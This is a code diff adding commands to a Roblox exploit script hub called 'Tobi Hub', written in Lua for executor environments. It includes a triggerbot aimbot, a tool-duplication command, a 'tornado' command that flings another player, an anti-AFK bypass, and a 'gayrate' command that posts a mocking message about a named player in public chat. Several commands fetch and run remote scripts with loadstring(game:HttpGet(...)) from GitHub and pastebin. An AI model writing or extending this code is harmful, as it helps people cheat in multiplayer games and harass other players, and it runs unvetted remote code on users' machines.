+	  
+	  if Speed < 0 then
+	  Speed = 0
+	  f = 0
+ end
+ end
+	if IsRunning then
+	Speed = LastSpeed
+   else
+	if not Speed == 0 then
+	 LastSpeed = Speed
+	end 
+	Speed = 0
+   end
+   end
+ end)
+ Speed = 0.1
+ wait(0.3)
+ hit:Sit(game:GetService("Players").LocalPlayer.Character.Humanoid)
+ SPart:Destroy()
+ wait(0.3)
+ local speaker = game.Players.LocalPlayer
+ local seat = speaker.Character:FindFirstChildOfClass('Humanoid').SeatPart
+  local vehicleModel = seat.Parent
+  repeat
+   if vehicleModel.ClassName ~= "Model" then
+	vehicleModel = vehicleModel.Parent
+   end
+  until vehicleModel.ClassName == "Model"
+  wait(0.1)
+  for i,v in pairs(vehicleModel:GetDescendants()) do
+   if v:IsA("BasePart") and v.CanCollide then
+	v.CanCollide = false
+   end
+  end
+ 
+ wait(0.2)
+ Speed = 80
+ local Spin = Instance.new("BodyAngularVelocity")
+ Spin.Name = "Spinning"
+ Spin.Parent = getRoot(speaker.Character)
+ Spin.MaxTorque = Vector3.new(0, math.huge, 0) 
+ Spin.AngularVelocity = Vector3.new(0,2000,0)
+ end
+ end)
+ end)
+ 
+ 
+ cmd.add({"tornado"}, {"tornado <player>", "Tornados the player to be in the sky"}, function(...)
+						 
+						 Username = (...)
+  
+ local target = getPlr(Username)
+ local THumanoidPart
+ local plrtorso
+ local TargetCharacter = target.Character
+	if TargetCharacter:FindFirstChild("Torso") then
+			plrtorso = TargetCharacter.Torso
+		elseif TargetCharacter:FindFirstChild("UpperTorso") then
+			plrtorso = TargetCharacter.UpperTorso
+		end
+		 local old = getChar().HumanoidRootPart.CFrame
+		 local tool = getBp():FindFirstChildOfClass("Tool") or getChar():FindFirstChildOfClass("Tool")
+		 if target == nil or tool == nil then return end
+		 local attWeld = attachTool(tool,CFrame.new(0,0,0))
+		 attachTool(tool,CFrame.new(0,0,0.2) * CFrame.Angles(math.rad(-90),0,0))
+		 tool.Grip = plrtorso.CFrame
+		 wait(0.07)
+ tool.Grip = CFrame.new(0, -7, -3)
+		 firetouchinterest(target.Character.Humanoid.RootPart,tool.Handle,0)
+		 firetouchinterest(target.Character.Humanoid.RootPart,tool.Handle,1)
+		 local Spin = Instance.new("BodyAngularVelocity")
+	 Spin.Name = "Spinning"
+	 Spin.Parent = getRoot(game.Players.LocalPlayer.Character)
+	 Spin.MaxTorque = Vector3.new(0, math.huge, 0)
+	 Spin.AngularVelocity = Vector3.new(0,40,0)
+ end)
+
+ 
+ cmd.add({"unspam", "unlag", "unchatspam", "unanimlag", "unremotespam"}, {"unspam", "Stop all attempts to lag/spam"}, function()
+	 lib.disconnect("spam")
+ end)
+ 
+ cmd.add({"respawn", "re"}, {"respawn", "Respawn your character"}, function()
+	 local old = getChar().HumanoidRootPart.CFrame
+	 respawn()
+	 wait()
+	 plr.CharacterAdded:Wait()
+	 getChar():WaitForChild("HumanoidRootPart").CFrame = old
+ end)
+ 
+ cmd.add({"seizure"}, {"seizure", "Gives you a seizure"}, function()
+	 
+	 spawn(function()
+		 local Anim = Instance.new("Animation")
+		 if game.Players.LocalPlayer.Character:FindFirstChild("UpperTorso") then
+		 Anim.AnimationId = "rbxassetid://507767968"
+		 else
+			 Anim.AnimationId = "rbxassetid://180436148"
+			 end
+		 local k = game.Players.LocalPlayer.Character.Humanoid:LoadAnimation(Anim)
+	  getgenv().ssss = game.Players.LocalPlayer:GetMouse()
+	  getgenv().Lzzz = false
+	  
+	  if Lzzz == false then
+	  getgenv().Lzzz = true
+		 if game.Players.LocalPlayer.Character:FindFirstChild("UpperTorso") then
+		 Anim.AnimationId = "rbxassetid://507767968"
+		 else
+			 Anim.AnimationId = "rbxassetid://180436148"
+			 end
+	  getgenv().currentnormal = game:GetService("Workspace").Gravity
+	  game:GetService("Workspace").Gravity = 196.2
+	  game:GetService("Players").LocalPlayer.Character:PivotTo(game:GetService("Players").LocalPlayer.Character:GetPivot() * CFrame.Angles(2, 0, 0))
+	  wait(0.5)
+	  game:GetService("Players").LocalPlayer.Character.Humanoid.PlatformStand = true
+	  game.Players.LocalPlayer.Character.Animate.Disabled = true
+	  
+		 k:Play()
+		 k:AdjustSpeed(10)
+		 
+	  game.Players.LocalPlayer.Character.Animate.Disabled = true
+		 else
+	  getgenv().Lzzz = false
+		 if game.Players.LocalPlayer.Character:FindFirstChild("UpperTorso") then
+		 Anim.AnimationId = "rbxassetid://507767968"
+		 else
+			 Anim.AnimationId = "rbxassetid://180436148"
+			 end
+	  game:GetService("Workspace").Gravity = currentnormal
+	  game:GetService("Players").LocalPlayer.Character.Humanoid.PlatformStand = false
+	  game:GetService("Players").LocalPlayer.Character.Humanoid.Jump = true
+		 k:Stop()
+	   
+	  game.Players.LocalPlayer.Character.Animate.Disabled = false
+	  game:GetService'RunService'.Heartbeat:Wait()
+	  for i = 1,10 do
+		  
+	  game.Players.LocalPlayer.Character.HumanoidRootPart.AssemblyLinearVelocity = Vector3.new(0, 0, 0)
+		 wait(0.1)
+		 end
+		  end
+	  game:GetService("RunService").RenderStepped:Connect(function()
+	  if Lzzz == true then
+				  game.Players.LocalPlayer.Character.HumanoidRootPart.CFrame = game.Players.LocalPlayer.Character.HumanoidRootPart.CFrame * CFrame.new(.075*math.sin(45*tick()), .075*math.sin(45*tick()),.075*math.sin(45*tick())) --angle*math.sin(velocity*tick())
+	  end
+	  end)
+	  end)
+	  
+ end)
+ 
+ cmd.add({"unseizure"}, {"unseizure", "Stops you from having a seizure not in real life noob"}, function(n)
+ 
+	 spawn(function()
+		 local Anim = Instance.new("Animation")
+		 if game.Players.LocalPlayer.Character:FindFirstChild("UpperTorso") then
+		 Anim.AnimationId = "rbxassetid://507767968"
+		 else
+			 Anim.AnimationId = "rbxassetid://180436148"
+			 end
+		 local k = game.Players.LocalPlayer.Character.Humanoid:LoadAnimation(Anim)
+	  getgenv().ssss = game.Players.LocalPlayer:GetMouse()
+	  getgenv().Lzzz = true
+	  
+	  if Lzzz == false then
+	  getgenv().Lzzz = true
+		 if game.Players.LocalPlayer.Character:FindFirstChild("UpperTorso") then
+		 Anim.AnimationId = "rbxassetid://507767968"
+		 else
+			 Anim.AnimationId = "rbxassetid://180436148"
+			 end
+	  getgenv().currentnormal = game:GetService("Workspace").Gravity
+	  game:GetService("Workspace").Gravity = 196.2
+	  game:GetService("Players").LocalPlayer.Character:PivotTo(game:GetService("Players").LocalPlayer.Character:GetPivot() * CFrame.Angles(2, 0, 0))
+	  wait(0.5)
+	  game:GetService("Players").LocalPlayer.Character.Humanoid.PlatformStand = true
+	  game.Players.LocalPlayer.Character.Animate.Disabled = true
+	  
+		 k:Play()
+		 k:AdjustSpeed(10)
+		 
+	  game.Players.LocalPlayer.Character.Animate.Disabled = true
+		 else
+	  getgenv().Lzzz = false
+		 if game.Players.LocalPlayer.Character:FindFirstChild("UpperTorso") then
+		 Anim.AnimationId = "rbxassetid://507767968"
+		 else
+			 Anim.AnimationId = "rbxassetid://180436148"
+			 end
+	  game:GetService("Workspace").Gravity = currentnormal
+	  game:GetService("Players").LocalPlayer.Character.Humanoid.PlatformStand = false
+	  game:GetService("Players").LocalPlayer.Character.Humanoid.Jump = true
+		 k:Stop()
+	   
+	  game.Players.LocalPlayer.Character.Animate.Disabled = false
+	  game:GetService'RunService'.Heartbeat:Wait()
+	  for i = 1,10 do
+		  
+	  game.Players.LocalPlayer.Character.HumanoidRootPart.AssemblyLinearVelocity = Vector3.new(0, 0, 0)
+		 wait(0.1)
+		 end
+		  end
+	  game:GetService("RunService").RenderStepped:Connect(function()
+	  if Lzzz == true then
+				  game.Players.LocalPlayer.Character.HumanoidRootPart.CFrame = game.Players.LocalPlayer.Character.HumanoidRootPart.CFrame * CFrame.new(.075*math.sin(45*tick()), .075*math.sin(45*tick()),.075*math.sin(45*tick())) --angle*math.sin(velocity*tick())
+	  end
+	  end)
+	  end)
+	  
+ end)
+ 
+ cmd.add({"antisit"}, {"antisit", "Antisit"}, function()
+			 Player.Character.Humanoid:SetStateEnabled("Seated", false)
+					 Player.Character.Humanoid.Sit = true
+					 
+					 
+					 
+					 wait();
+					 
+					 Notify({
+					 Description = "Anti sit enabled";
+					 Title = "Tobi Hub";
+					 Duration = 5;
+					 
+ });
+ end)
+ 
+ cmd.add({"unantisit"}, {"unantisit", "Disable antisit command"}, function()
+		 Player.Character.Humanoid:SetStateEnabled("Seated", true)
+					 Player.Character.Humanoid.Sit = false
+					 
+					 
+					 
+					 wait();
+					 
+					 Notify({
+					 Description = "Anti sit disabled";
+					 Title = "Tobi Hub";
+					 Duration = 5;
+					 
+ });
+ end)
+ 
+ cmd.add({"lay"}, {"lay", "zzzzzzzz"}, function()
+	 local Human = game.Players.LocalPlayer.Character and game.Players.LocalPlayer.Character.Humanoid
+	 if not Human then
+		 return
+	 end
+	 Human.Sit = true
+	 task.wait(.1)
+	 Human.RootPart.CFrame = Human.RootPart.CFrame * CFrame.Angles(math.pi * .5, 0, 0)
+	 for _, v in ipairs(Human:GetPlayingAnimationTracks()) do
+		 v:Stop()
+	 end
+ end)
+ 
+ cmd.add({"trip"}, {"trip", "get up NOW"}, function()
+	game.Players.LocalPlayer.Character:FindFirstChildOfClass("Humanoid"):ChangeState(0)
+	game.Players.LocalPlayer.Character:FindFirstChild("HumanoidRootPart").Velocity = game.Players.LocalPlayer.Character:FindFirstChild("HumanoidRootPart").CFrame.LookVector * 25
+ end)
+ 
+ cmd.add({"checkrfe"}, {"checkrfe", "Checks if the game has respect filtering enabled off"}, function()
+		 if game:GetService("SoundService").RespectFilteringEnabled == true then
+ 
+			 Notify({
+				 Description = "Respect Filtering Enabled is on";
+				 Title = "Tobi Hub";
+				 Duration = 5;
+				 
+				 });
+			 else
+				 
+ Notify({
+	 Description = "Respect Filtering Enabled is off";
+	 Title = "Tobi Hub";
+	 Duration = 5;
+	 
+	 });
+ end
+ end)
+ 
+ cmd.add({"sit"}, {"sit", "Sit your player"}, function()
+	 local hum = character:FindFirstChildWhichIsA("Humanoid")
+	 if hum then
+		 hum.Sit = true
+	 end
+ end)
+ 
+ cmd.add({"spin"}, {"spin", "Spin yourself at the speed you want"}, function(d)
+	 local spinSpeed = tonumber(d)
+	 if d and isNumber(d) then
+		 spinSpeed = (d)
+	 end
+	 for i,v in pairs(getRoot(game.Players.LocalPlayer.Character):GetChildren()) do
+		 if v.Name == "Spinning" then
+			 v:Destroy()
+		 end
+	 end
+	 local Spin = Instance.new("BodyAngularVelocity")
+	 Spin.Name = "Spinning"
+	 Spin.Parent = getRoot(speaker.Character)
+	 Spin.MaxTorque = Vector3.new(0, math.huge, 0)
+	 Spin.AngularVelocity = Vector3.new(0,spinSpeed,0)
+ end)
+ 
+ cmd.add({"oldroblox"}, {"oldroblox", "Old skybox and studs"}, function()
+	 for i,v in pairs(workspace:GetDescendants()) do
+		 if v:IsA("BasePart") then
+			 local dec = Instance.new("Texture", v)
+			 dec.Texture = "rbxassetid://48715260"
+			 dec.Face = "Top"
+			 dec.StudsPerTileU = "1"
+			 dec.StudsPerTileV = "1"
+			 dec.Transparency = v.Transparency
+			 v.Material = "Plastic"
+			 local dec2 = Instance.new("Texture", v)
+			 dec2.Texture = "rbxassetid://20299774"
+			 dec2.Face = "Bottom"
+			 dec2.StudsPerTileU = "1"
+			 dec2.StudsPerTileV = "1"
+			 dec2.Transparency = v.Transparency
+			 v.Material = "Plastic"
+		 end
+	 end
+	 game.Lighting.ClockTime = 12
+	 game.Lighting.GlobalShadows = false
+	 game.Lighting.Outlines = false
+	 for i,v in pairs(game.Lighting:GetDescendants()) do
+		 if v:IsA("Sky") then
+			 v:Destroy()
+		 end
+	 end
+	 local sky = Instance.new("Sky", game.Lighting)
+	 sky.SkyboxBk = "rbxassetid://161781263"
+	 sky.SkyboxDn = "rbxassetid://161781258"
+	 sky.SkyboxFt = "rbxassetid://161781261"
+	 sky.SkyboxLf = "rbxassetid://161781267"
+	 sky.SkyboxRt = "rbxassetid://161781268"
+	 sky.SkyboxUp = "rbxassetid://161781260"
+ end)
+ 
+ cmd.add({"f3x", "fex"}, {"f3x", "F3X for client"}, function()
+	 loadstring(game:GetObjects("rbxassetid://6695644299")[1].Source)()
+ end)
+ 
+ cmd.add({"dupetools"}, {"dupetools [amount]", "Probably the fastest tool duping method"}, function(...)
+ _G.ammount = (...)
+ for i=1,_G.ammount do
+ loadstring(game:HttpGet("https://raw.githubusercontent.com/joshclark756/joshclark756-s-scripts/main/dupetools.lua",true))()
+ end
+ end)
+ 
+		 cmd.add({"harked", "comet"}, {"harked (comet)", "Executes Comet which is like harked"}, function()
+			 Notify({
+ Description = "Join the discord to see supported games! Use the discord command to get the invite";
+ Title = "Tobi Hub";
+ Duration = 7;
+ 
+ });
+	
+loadstring(game:HttpGet("https://raw.githubusercontent.com/FilteringEnabled/FE/main/Comet"))();
+			 end)
+ 
+			 cmd.add({"triggerbot", "tbot"}, {"triggerbot (tbot)", "Executes a script that automatically clicks the mouse when the mouse is on a player"}, function()
+ local ToggleKey = Enum.KeyCode.Q
+ 
+ 
+ local Player = game:GetService("Players").LocalPlayer
+ local Char = Player.Character or player.CharacterAdded:wait(1)
+ local Root = Char.HumanoidRootPart or Char:WaitForChild("HumanoidRootPart")
+ local Camera = game.Workspace.CurrentCamera
+ local Mouse = Player:GetMouse()
+ local PlayerTeam = Player.Team
+ local Neutral = Player.Neutral
+ local UIS = game:GetService("UserInputService")
+ local Toggled = false
+ 
+ ---==GUI==---
+ local GUI = Instance.new("ScreenGui")
+ local On = Instance.new("TextLabel")
+ local uicorner = Instance.new("UICorner")
+ GUI.Name = "GUI"
+ GUI.Parent = game.CoreGui --game.Players.LocalPlayer:WaitForChild("PlayerGui")
+ On.Name = "On"
+ On.Parent = GUI
+ On.BackgroundColor3 = Color3.fromRGB(12, 4, 20)
+ On.BackgroundTransparency = 0.14
+ On.BorderSizePixel = 0
+ On.Position = UDim2.new(0.880059958, 0, 0.328616381, 0)
+ On.Size = UDim2.new(0, 160, 0, 20)
+ On.Font = Enum.Font.SourceSans
+ On.Text = "TriggerBot On: false"
+ On.TextColor3 = Color3.new(1, 1, 1)
+ On.TextScaled = true
+ On.TextSize = 14
+ On.TextWrapped = true
+ uicorner.Parent = On
+ ---End Gui--
+ 
+ local FindTeams = function()
+	 local CC1 = false
+	 local CC2 = false
+	 
+ if PlayerTeam ~= nil and Neutral == false then
+		 if #game:GetService("Teams"):GetTeams() > 0 then
+		 CC1 = true
+		 for i, v in pairs(game:GetService("Teams"):GetTeams()) do
+			 if #v:GetPlayers() > 0 and v ~= PlayerTeam and CC1 == true then
+				 CC2 = true
+			 elseif #v:GetPlayers() <= 0 and CC1 == true then
+				 return "FFA"
+			 end
+		 end
+		 elseif #game:GetService("Teams"):GetTeams() <= 0 then
+			 return "FFA"
+		 end
+ elseif Neutral == true then
+	 return "FFA"	
+ elseif PlayerTeam == nil then
+	 return "FFA"
+ end
+ if CC1 == true and CC2 == true then
+	 return "TEAMS"
+ end
+ end
+ --{[/| Functions |\]}--
+ 
+ function Click()
+	 mouse1click()
+	 --print("Tripped")
+ end
+ function CastRay(Mode)
+	 local RaySPTR = Camera:ScreenPointToRay(Mouse.X, Mouse.Y) --Hence the var name, the magnitude of this is 1.
+	 local NewRay = Ray.new(RaySPTR.Origin, RaySPTR.Direction * 9999)
+	 local Target, Position = workspace:FindPartOnRayWithIgnoreList(NewRay, {Char,workspace.CurrentCamera})
+	 if Target and Position and game:GetService("Players"):GetPlayerFromCharacter(Target.Parent) and Target.Parent.Humanoid.Health > 0 or Target and Position and game:GetService("Players"):GetPlayerFromCharacter(Target.Parent.Parent) and Target.Parent.Parent.Humanoid.Health > 0 then
+		 local TPlayer = game:GetService("Players"):GetPlayerFromCharacter(Target.Parent) or game:GetService("Players"):GetPlayerFromCharacter(Target.Parent.Parent)
+		 if TPlayer.Team ~= PlayerTeam and Mode ~= "FFA" and TPlayer ~= Player then
+			 Click()
+		 elseif TPlayer.Team == PlayerTeam and TPlayer ~= Player then
+			 if Mode == "FFA" then
+				 Click()
+			 end
+		 end
+	 end
+ end
+ --End Functions--
+ UIS.InputBegan:Connect(function(Input)
+	 if Input.KeyCode == ToggleKey then
+		 Toggled = not Toggled
+		 On.Text = "Trigger Bot On: ".. tostring(Toggled)
+	 end
+ end)
+ 
+ local PreMode = FindTeams()
+ local O = false
+ game:GetService("RunService").Stepped:Connect(function()
+		 local Mode = FindTeams()
+	 if O == false then
+		 O = true
+		 print(Mode)
+	 end
+	 if Mode ~= PreMode then
+		 PreMode = Mode
+		 print(Mode)
+	 end
+	 if Toggled == true then
+ 
+	 CastRay(Mode)
+ end
+ end)
+ 
+ print("BrokenCoding's Trigger Bot V4 Loaded")
+ spawn(function()
+	 wait(2)
+	 Loaded:Destroy()
+ end)
+ 
+ 
+ 
+ wait();
+ 
+ Notify({
+ Description = "Keybind: Q";
+ Title = "Tobi Hub";
+ Duration = 5;
+ 
+ });
+				 end)
+ 
+			 
+		 cmd.add({"nofog"}, {"nofog", "Removes all fog from the game"}, function()
+			 local Lighting = game.Lighting
+			 Lighting.FogEnd = 100000
+			 for i,v in pairs(Lighting:GetDescendants()) do
+				 if v:IsA("Atmosphere") then
+					 v:Destroy()
+				 end
+			 end
+			 end)
+ 
+			 cmd.add({"antiafk", "noafk"}, {"antiafk (noafk)", "Makes you not be kicked for being afk for 20 mins"}, function()
+				 
+				 
+				 
+				 wait();
+				 
+				 Notify({
+				 Description = "Anti AFK has been enabled";
+				 Title = "Tobi Hub";
+				 Duration = 5;
+				 
+ });
+				 ANTIAFK = game.Players.LocalPlayer.Idled:connect(function()
+					 game:FindService("VirtualUser"):Button2Down(Vector2.new(0,0),workspace.CurrentCamera.CFrame)
+					 task.wait(1)
+					 game:FindService("VirtualUser"):Button2Up(Vector2.new(0,0),workspace.CurrentCamera.CFrame)
+					 end)
+				 end)
+	 
+ 
+				 cmd.add({"antiattach", "noattach"}, {"antiattach (noattach)", "Makes you not be able to be attached by using a item"}, function()
+					 local Tools = {}
+					 for i,v in pairs(game.Players.LocalPlayer.Character:GetChildren()) do
+						 if v:IsA("Tool") then
+							 table.insert(Tools,v:GetDebugId())
+						 end
+					 end
+					 for i,v in pairs(game.Players.LocalPlayer.Backpack:GetChildren()) do
+						 if v:IsA("Tool") then
+							 table.insert(Tools,v:GetDebugId())
+						 end
+					 end
+					 AAttach = game.Players.LocalPlayer.Character.ChildAdded:Connect(function(instance)
+						 if instance:IsA("Tool") and not table.find(Tools,instance:GetDebugId()) then
+							 task.wait()
+							 instance.Parent = nil
+						 end
+						 end)
+						 
+						 
+						 
+						 wait();
+						 
+						 Notify({
+						 Description = "Anti attach enabled";
+						 Title = "Tobi Hub";
+						 Duration = 5;
+						 
+ });
+					 end)
+ 
+					 cmd.add({"unantiattach", "unnoattach"}, {"unantiattach (unnoattach)", "Makes you to be able for others to attach you"}, function()
+						 if AAttach then
+							 AAttach:Disconnect()
+							 
+							 
+							 
+							 wait();
+							 
+							 Notify({
+							 Description = "Anti attach disabled";
+							 Title = "Tobi Hub";
+							 Duration = 5;
+							 
+ });
+						 else
+							 
+							 
+							 
+							 wait();
+							 
+							 Notify({
+							 Description = "Anti attach already disabled";
+							 Title = "Tobi Hub";
+							 Duration = 5;
+							 
+ });
+						 end
+						 end)
+ 
+						 cmd.add({"setspawn", "spawnpoint", "ss"}, {"setspawn (spawnpoint, ss)", "Makes your spawn point be in the place where your character is"}, function()
+							 
+							 
+							 
+							 wait();
+							 
+							 Notify({
+							 Description = "Spawn has been set";
+							 Title = "Tobi Hub";
+							 Duration = 5;
+							 
+ });
+							 local stationaryrespawn = true
+ local needsrespawning = false
+ local haspos = false
+ local pos = CFrame.new()
+ 
+ game:GetService("UserInputService").InputBegan:connect(StatRespawn)
+ 
+ game:GetService('RunService').Stepped:connect(function()
+ 
+ if stationaryrespawn == true and game.Players.LocalPlayer.Character.Humanoid.Health == 0 then
+ if haspos == false then
+ pos = game.Players.LocalPlayer.Character.HumanoidRootPart.CFrame
+ haspos = true
+ end
+ needsrespawning = true
+ end
+ 
+ if needsrespawning == true then
+ game.Players.LocalPlayer.Character.HumanoidRootPart.CFrame = pos
+ end
+ end)
+
+ game.Players.LocalPlayer.CharacterAdded:connect(function()
+ wait(0.6)
+ needsrespawning = false
+ haspos = false
+ end)
+							 end)
+							 
+ cmd.add({"hamster"}, {"hamster <speed>", "Hamster ball"}, function(...)
+	-- [[ skidded ]] --
+ local UserInputService = game:GetService("UserInputService")
+ local RunService = game:GetService("RunService")
+ local Camera = workspace.CurrentCamera
+ 
+ local SPEED_MULTIPLIER = (...)
+ local JUMP_POWER = 60
+ local JUMP_GAP = 0.3
+ 
+ if (...) == nil then
+	 SPEED_MULTIPLIER = 30
+	 end
+ 
+ local character = game.Players.LocalPlayer.Character
+ 
+ for i,v in ipairs(character:GetDescendants()) do
+	if v:IsA("BasePart") then
+		v.CanCollide = false
+	end
+ end
+ 
+ local ball = character.HumanoidRootPart
+ ball.Shape = Enum.PartType.Ball
+ ball.Size = Vector3.new(5,5,5)
+ local humanoid = character:WaitForChild("Humanoid")
+ local params = RaycastParams.new()
+ params.FilterType = Enum.RaycastFilterType.Blacklist
+ params.FilterDescendantsInstances = {character}
+ 
+ local tc = RunService.RenderStepped:Connect(function(delta)
+	ball.CanCollide = true
+	humanoid.PlatformStand = true
+ if UserInputService:GetFocusedTextBox() then return end
+ if UserInputService:IsKeyDown("W") then
+ ball.RotVelocity -= Camera.CFrame.RightVector * delta * SPEED_MULTIPLIER
+ end
+ if UserInputService:IsKeyDown("A") then
+ ball.RotVelocity -= Camera.CFrame.LookVector * delta * SPEED_MULTIPLIER
+ end
+ if UserInputService:IsKeyDown("S") then
+ ball.RotVelocity += Camera.CFrame.RightVector * delta * SPEED_MULTIPLIER
+ end
+ if UserInputService:IsKeyDown("D") then
+ ball.RotVelocity += Camera.CFrame.LookVector * delta * SPEED_MULTIPLIER
+ end
+ end)
+ 
+ UserInputService.JumpRequest:Connect(function()
+ local result = workspace:Raycast(
+ ball.Position,
+ Vector3.new(
+ 0,
+ -((ball.Size.Y/2)+JUMP_GAP),
+ 0
+ ),
+ params
+ )
+ if result then
+ ball.Velocity = ball.Velocity + Vector3.new(0,JUMP_POWER,0)
+ end
+ end)
+ 
+ Camera.CameraSubject = ball
+ humanoid.Died:Connect(function() tc:Disconnect() end)
+ end)
+ 
+				 cmd.add({"unantiafk", "unnoafk"}, {"unantiafk (unnoafk)", "Makes you able to be kicked for being afk for 20 mins"}, function()
+					 if ANTIAFK then
+						 ANTIAFK:Disconnect()
+						 wait();
+						 
+						 Notify({
+						 Description = "Anti AFK disabled";
+						 Title = "Tobi Hub";
+						 Duration = 5;
+						 
+ });
+					 else 
+						 wait();
+						 
+						 Notify({
+						 Description = "Anti AFK already disabled";
+						 Title = "Tobi Hub";
+						 Duration = 5;
+						 
+ });
+					 end
+					 end)
+ 
+			 cmd.add({"toolgui"}, {"toolgui", "cool tool ui aka replication ui made by 0866"}, function()
+				 loadstring(game:HttpGet("https://pastebin.com/raw/vr2YVyF6"))();
+ wait();
+ 
+ Notify({
+ Description = "For a better experience, use R6 if you want tools do ;dupetools 5";
+ Title = "Tobi Hub";
+ Duration = 5;
+ 
+ });
+				 end)
+ 
+				 cmd.add({"clicktp"}, {"clicktp", "Teleport where your mouse is"}, function()
+					 mouse = game.Players.LocalPlayer:GetMouse()
+ tool = Instance.new("Tool")
+ tool.RequiresHandle = false
+ tool.Name = "Click TP"
+ tool.Activated:connect(function()
+ local pos = mouse.Hit+Vector3.new(0,2.5,0)
+ pos = CFrame.new(pos.X,pos.Y,pos.Z)
+ game.Players.LocalPlayer.Character.HumanoidRootPart.CFrame = pos
+ end)
+ tool.Parent = game.Players.LocalPlayer.Backpack
+ wait(0.07)
+ local TweenService = game:GetService("TweenService")
+ local UserInputService = game:GetService("UserInputService")
+ local Players = game:GetService("Players")
+ 
+ local tool = Instance.new("Tool")
+ tool.RequiresHandle = false
+ tool.Name = "Tween Click TP"
+ local function onActivated()
+	 local mouse = Players.LocalPlayer:GetMouse()
+	 local pos = mouse.Hit + Vector3.new(0,2.5,0)
+	 local humanoidRootPart = Players.LocalPlayer.Character.HumanoidRootPart
+ 
+	 local tweenInfo = TweenInfo.new(
+		 1,
+		 Enum.EasingStyle.Quad,
+		 Enum.EasingDirection.Out,
+		 0,
+		 false,
+		 0
+	 )
+ 
+	 local tween = TweenService:Create(humanoidRootPart, tweenInfo, {
+		 CFrame = CFrame.new(pos.X, pos.Y, pos.Z)
+	 })
+ 
+	 tween:Play()
+ end
+ 
+ tool.Activated:Connect(onActivated)
+ tool.Parent = Players.LocalPlayer.Backpack
+					 end)
+ 
+ cmd.add({"dex"}, {"dex", "Using this you can see the parts / guis / scripts etc with this. A really good and helpful script."}, function()
+	-- thanks to moon for this dex / best dex out there
+	 loadstring(game:HttpGet("https://raw.githubusercontent.com/infyiff/backup/main/dex.lua"))()
+ end)
+		 
+			 cmd.add({"antikill"}, {"antikill", "Makes exploiters not be able to kill you"}, function()
+					 Player.Character.Humanoid:SetStateEnabled("Seated", false)
+					 Player.Character.Humanoid.Sit = true
+					 wait();
+					 
+					 Notify({
+					 Description = "Anti kill enabled";
+					 Title = "Tobi Hub";
+					 Duration = 5;
+					 
+ });
+			 end)
+			 
+ cmd.add({"gayrate"}, {"gayrate <player>", "Gay scale of a player"}, function(...)
+ Username = (...)
+ target = getPlr(Username)
+	 local coolPercentage = math.random(1, 100)
+	 rate = target.Name .. ' is ' .. coolPercentage .. '% gay'
+	  game.ReplicatedStorage.DefaultChatSystemChatEvents.SayMessageRequest:FireServer(rate, 'All')
+ end)
+ 
+ cmd.add({"coolrate"}, {"coolrate <player>", "Cool scale of a player"}, function(...)
+ Username = (...)
+ target = getPlr(Username)
+	 local coolPercentage = math.random(1, 100)
+	 rate = target.Name .. ' is ' .. coolPercentage .. '% cool'
+	  game.ReplicatedStorage.DefaultChatSystemChatEvents.SayMessageRequest:FireServer(rate, 'All')
+ end)
+ 
+			 cmd.add({"unantikill"}, {"unantikill", "Makes exploiters to be able to kill you"}, function()
+				 Player.Character.Humanoid:SetStateEnabled("Seated", true)
+				 Player.Character.Humanoid.Sit = false
+				 
+				 
+				 
+				 wait();
+				 
+				 Notify({
+				 Description = "Anti kill disabled";
+				 Title = "Tobi Hub";
+				 Duration = 5;
+				 
+ });
+		 end)
+
+		 AntiFling = false
+			 cmd.add({"antifling"}, {"antifling", "makes it so you cant collide with others"}, function()
+ AntiFling = true
+
+ local function NoCollision(PLR)
+	 if AntiFling and PLR.Character then
+		 for _,x in pairs(PLR.Character:GetDescendants()) do
+			 if x:IsA("BasePart") and x.CanCollide then
+				 x.CanCollide = false
+			 end
+		 end
+	 end
+ end
+ for _,v in pairs(game.Players:GetPlayers()) do
+	 if v ~= game.Players then
+		 local antifling = game:GetService('RunService').Stepped:connect(function()
+			 NoCollision(v)
+		 end)
+	 end
+ end
+ game.Players.PlayerAdded:Connect(function()
+	 if v ~= game.Players.LocalPlayer and antifling then
+		 local antifling = game:GetService('RunService').Stepped:connect(function()
+			NoCollision(v)
+		 end)
+	 end
+ end)
+ 
+ wait();
+ Notify({
+ Description = "Anti fling enabled";
+ Title = "Tobi Hub";
+ Duration = 5;
+ 
+});
+			 end)
+
+			 cmd.add({"unantifling"}, {"unantifling", "removes antifling"}, function()
+AntiFling = true
+
+wait();
+Notify({
+Description = "Anti fling disabled";
+Title = "Tobi Hub";
+Duration = 5;
+
+});
+
+for _,v in pairs(game.Players:GetPlayers()) do
+	if v ~= game.Players then
+char = v.Character
+for _,x in pairs(char:GetDescendants()) do
+	if x:IsA("BasePart") then
+		x.CanCollide = true
+	end
+end
+	end
+end
+			 end)
+ 
+			 cmd.add({"gravitygun"}, {"gravitygun", "Probably the best gravity gun script thats fe"}, function()
+				wait();
+				Notify({
+				Description = "Wait a few seconds for it to load";
+				Title = "Tobi Hub";
+				Duration = 5;
+				
+});
+				 loadstring(game:HttpGet("https://raw.githubusercontent.com/qipurblx/Script/main/Gravity%20Gun"))()
+			 end)
+ 
+			 local function notifyNPCCommand(message)
+    pcall(function() Notify({Description=tostring(message), Title="TOBI HUB", Duration=4}) end)
+end
+
+local function forEachLocalNPC(callback)
+    local count, seen = 0, {}
+    local ok, descendants = pcall(function() return workspace:GetDescendants() end)
+    if not ok or type(descendants) ~= "table" then return 0 end
+    local PlayersService = game:GetService("Players")
+    for _, object in ipairs(descendants) do
+        if object and object:IsA("Humanoid") then
+            local model = object.Parent
+            if model and model:IsA("Model") and not seen[model] then
+                seen[model] = true
+                local isPlayer = false
+                pcall(function() isPlayer = PlayersService:GetPlayerFromCharacter(model) ~= nil end)
+                local root = model:FindFirstChild("HumanoidRootPart") or model:FindFirstChild("Torso") or model:FindFirstChild("UpperTorso") or model:FindFirstChild("Head")
+                if root and not isPlayer then
+                    local actionOk = pcall(callback, object, model, root)
+                    if actionOk then count = count + 1 end
+                end
+            end
+        end
+    end
+    return count
+end
+
+cmd.add({"flingnpcs"}, {"flingnpcs", "Raises the HipHeight of local NPCs"}, function()
+    local count = forEachLocalNPC(function(humanoid) humanoid.HipHeight = 1024 end)
+    notifyNPCCommand("NPCs afetados localmente: " .. count)
+end)
+
+cmd.add({"voidnpcs"}, {"voidnpcs", "Lowers the HipHeight of local NPCs"}, function()
+    local count = forEachLocalNPC(function(humanoid) humanoid.HipHeight = -1024 end)
+    notifyNPCCommand("NPCs afetados localmente: " .. count)
+end)
+
+cmd.add({"npcfollow"}, {"npcfollow", "Makes local NPCs move toward you once"}, function()
+    local player = game:GetService("Players").LocalPlayer
+    local character = player and player.Character
+    local root = character and character:FindFirstChild("HumanoidRootPart")
